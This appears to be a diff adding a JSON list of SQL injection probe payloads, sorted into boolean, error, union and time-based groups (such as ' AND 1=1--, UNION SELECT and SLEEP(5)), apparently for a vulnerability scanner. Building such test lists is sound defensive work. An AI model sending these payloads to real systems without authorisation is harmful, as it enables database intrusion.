@@ -1,0 +1,24 @@
+{
+    "boolean": [
+        "' AND 1=1--",
+        "' AND 1=2--",
+        "\" AND 1=1--",
+        "\" AND 1=2--"
+    ],
+    "error": [
+        "'",
+        "\"",
+        "')",
+        "\")"
+    ],
+    "union": [
+        "UNION SELECT ALL 1",
+        "UNION SELECT ALL 1,2",
+        "UNION SELECT ALL 1,2,3"
+    ],
+    "time": [
+        "SLEEP(5)",
+        "WAITFOR DELAY '0:0:5'",
+        "BENCHMARK(5000000,MD5(1))"
+    ]
+}
